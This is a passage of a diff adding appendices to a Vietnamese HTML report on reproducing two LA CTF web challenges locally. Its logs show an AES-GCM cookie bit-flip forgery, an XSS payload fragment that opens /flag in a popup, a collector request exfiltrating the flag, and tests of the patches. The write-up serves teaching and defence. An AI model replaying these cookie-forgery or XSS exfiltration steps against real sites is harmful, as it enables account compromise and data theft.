+  Content-Security-Policy: default-src 'none'; script-src 'unsafe-inline'
+  Content-Type: text/html; charset=utf-8
+  body: &lt;b&gt;hello report&lt;/b&gt;
+GET  http://127.0.0.1:8081/flag -&gt; HTTP 400
+  Content-Security-Policy: None
+  body: you have to POST the flag this time &gt;:)</pre>
+
+  <h3 class="subsub">B.2. Khai thác zero-trust (zero-trust-exploit.txt)</h3>
+  <pre>[*] Target URL        : http://127.0.0.1:8080
+[*] Cookie format      : base64(iv).base64(tag).base64(ct)
+[*] iv=16 bytes, tag=16 bytes, ct=62 bytes
+[*] ciphertext (b64)   : ZROHdYRtWGenBN19TZ/WRCbPECKLR2jpuhfRR8KHZIfKC0XvVyJrfgoW/E3LX0KlrT4ntfwEtD/WwhSSQ2o=
+[*] Known plaintext    : {"tmpfile":"/tmp/pastestore/&lt;32 hex&gt;"}
+[*] Desired plaintext  : {"tmpfile":"/flag.txt","k":"&lt;32 hex&gt;"}
+[*] Ciphertext bytes changed: 14 (offsets 13..27)
+[*] Forged ct (b64)    : ZROHdYRtWGenBN19TY3XVW6RBSmLADe/vkeOSsKHZIfKC0XvVyJrfgoW/E3LX0KlrT4ntfwEtD/WwhSSQ2o=
+[*] HTTP status       : 200
+[*] Server response textarea content:
+    lactf{m4yb3_st1ck_t0_l1br4r1es_wr1tt3n_by_comp3t3nt_p3opl3}
+[+] FLAG: lactf{m4yb3_st1ck_t0_l1br4r1es_wr1tt3n_by_comp3t3nt_p3opl3}</pre>
+
+  <h3 class="subsub">B.3. Chuỗi request của california-state-police (http-proxy.log + collector.log, trích)</h3>
+  <pre>[proxy] POST /report -&gt; 302 | reqBody=764B | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=- | body="Found. Redirecting to /report/67318632-..."
+[proxy] GET /report/67318632-... -&gt; 200 | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=adminpw=&lt;redacted&gt; | body="&lt;h2&gt;crime report&lt;/h2&gt;&lt;script&gt;const w=window.open('/flag');..."
+[proxy] GET /flag -&gt; 400 | reqBody=0B | CSP=- | Cookie=adminpw=&lt;redacted&gt; | body="you have to POST the flag this time &gt;:)"
+[proxy] POST /flag -&gt; 200 | reqBody=0B | CSP=- | Cookie=adminpw=&lt;redacted&gt; | body="lactf{m4yb3_g1v1ng_fr33_xss_1s_jus7_4_b4d_1d3a}"
+[collector] GET /collect?d=lactf%7Bm4yb3_g1v1ng_fr33_xss_1s_jus7_4_b4d_1d3a%7D | ua=...HeadlessChrome/159.0.0.0...</pre>
+  <p class="small">Ghi chú: proxy cũng ghi nhận một request <code>GET /favicon.ico -&gt; 404</code> của trình duyệt; dòng này không ảnh hưởng chuỗi khai thác và được lược bỏ trong trích đoạn.</p>
+
+  <h3 class="subsub">B.4. Thí nghiệm đối chứng – fetch trực tiếp bị CSP chặn</h3>
+  <pre>[main] console.error: Connecting to 'http://127.0.0.1:8086/flag' violates the following Content Security Policy
+directive: "default-src 'none'". Note that 'connect-src' was not explicitly set, so 'default-src' is used as a
+fallback. The action has been blocked.
+[main] console.error: Fetch API cannot load http://127.0.0.1:8086/flag. Refused to connect because it violates the
+document's Content Security Policy.
+[main] pageerror: Failed to fetch
+[-] No flag captured (patched server, CSP applied to /flag, or bot did not run).</pre>
+
+  <h3 class="subsub">B.5. Kiểm chứng bản vá</h3>
+  <pre># zero-trust fixed (port 8082): cùng script, cùng kiểu cookie giả mạo
+[*] Known plaintext    : {"tmpfile":"/tmp/pastestore/&lt;32 hex&gt;"}
+[*] Desired plaintext  : {"tmpfile":"/flag.txt","k":"&lt;32 hex&gt;"}
+[*] Ciphertext bytes changed: 14 (offsets 13..27)
+[*] Server response textarea content:
+    there's no paste data yet!
+[-] Flag not found in response (server may be patched).
+# docker logs lactf-zero-trust-fixed
+Listening on port 8080 (HARDENED: cipher.final() enabled)
+[auth] rejected invalid cookie: Unsupported state or unable to authenticate data
+
+# california-state-police fixed mode=csp (proxy 8087 -> 8083): /flag nay có CSP
+[proxy] GET /flag -&gt; 400 | reqBody=0B | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=adminpw=&lt;redacted&gt; | body="you have to POST the flag this time &gt;:)"
+(không có request POST /flag và không có request tới collector)
+[-] No flag captured (patched server, CSP applied to /flag, or bot did not run).
+# biến thể escape (8084) và both (8085): không popup / không beacon, collector rỗng</pre>
+
+  <h2 class="sub">Phụ lục C. Ảnh chụp màn hình bổ sung</h2>
+  <div class="fig-row">
+    <figure><div class="shot-crop" style="height:36mm;"><img src="../evidence/screenshots/csp-01-home.png"></div><div class="caption">Hình C.1. Trang chủ california-state-police: giao diện không CSS, form gửi crime.</div></figure>
+    <figure><div class="shot-crop" style="height:36mm;"><img src="../evidence/screenshots/csp-02-report-form.png"></div><div class="caption">Hình C.2. Form report với payload XSS đang được nhập (phần cuối chuỗi dài).</div></figure>
+  </div>
+  <div class="fig-row">
+    <figure><div class="shot-crop" style="height:31mm;"><img src="../evidence/screenshots/zt-01-initial.png"></div><div class="caption">Hình C.3. zero-trust trước khai thác.</div></figure>
+    <figure><div class="shot-crop" style="height:31mm;"><img src="../evidence/screenshots/zt-02-exploited-flag.png"></div><div class="caption">Hình C.4. zero-trust sau khai thác.</div></figure>
+  </div>
+  <div class="fig-row">
+    <figure><div class="shot-crop" style="height:25mm;"><img src="../evidence/screenshots/csp-bot-popup-8086-stage2-1.png"></div><div class="caption">Hình C.5. Popup tầng 2 trên server gốc: đọc được flag.</div></figure>
+    <figure><div class="shot-crop" style="height:25mm;"><img src="../evidence/screenshots/csp-bot-popup-8087-stage2-1.png"></div><div class="caption">Hình C.6. Popup tầng 2 sau bản vá CSP: fetch bị chặn, chỉ còn “exfiltrating...”.</div></figure>
+  </div>
+
+  <h2 class="sub">Phụ lục D. Danh mục bằng chứng và đối chiếu yêu cầu</h2>
+  <table>
+    <tr><th>Yêu cầu của đồ án [5]</th><th>Sản phẩm tương ứng</th></tr>
+    <tr><td>Xác định bối cảnh, mục tiêu, biện minh lựa chọn</td><td>Mục 1, 2, 3; Bảng 1–4</td></tr>
+    <tr><td>Kiến thức nền liên quan</td><td>Mục 3 (AES-GCM/CTR, cookie, CSP, middleware, same-origin, popup, document.write)</td></tr>
+    <tr><td>Môi trường thực nghiệm</td><td>Mục 4; Bảng 2–3; <code>environment.txt</code>; Dockerfile gốc</td></tr>
+    <tr><td>Quy trình từng bước, lỗi và cách xử lý</td><td>Mục 5; Phụ lục A, B</td></tr>
+    <tr><td>Bằng chứng, kết quả</td><td>Mục 6; Bảng 5; log <code>*.txt</code>, <code>http-proxy.log</code>, <code>collector.log</code>, ảnh Hình 1–4, C.1–C.6</td></tr>
+    <tr><td>Tùy biến / mở rộng</td><td>Mục 8; script tham số hóa; 3 chế độ bản vá; bot/collector/proxy tự viết</td></tr>
+    <tr><td>Phân tích tấn công và phòng thủ</td><td>Mục 7; Bảng 6–7; thí nghiệm đối chứng và kiểm chứng bản vá</td></tr>
+    <tr><td>Đánh giá, phản biện, tự học</td><td>Mục 9; so sánh với lời giải tham khảo [14]; hạn chế và hướng mở rộng</td></tr>
+    <tr><td>Trích dẫn nguồn, đạo đức thực nghiệm</td><td>Mục 11 (15 tài liệu); ghi chú phạm vi cục bộ 127.0.0.1</td></tr>
+  </table>
+  <div class="caption">Bảng D.1. Đối chiếu sản phẩm với yêu cầu nội dung của đồ án.</div>
+  <p class="sig">— Hết báo cáo —</p>
+</section>
+
+</body>
+</html>
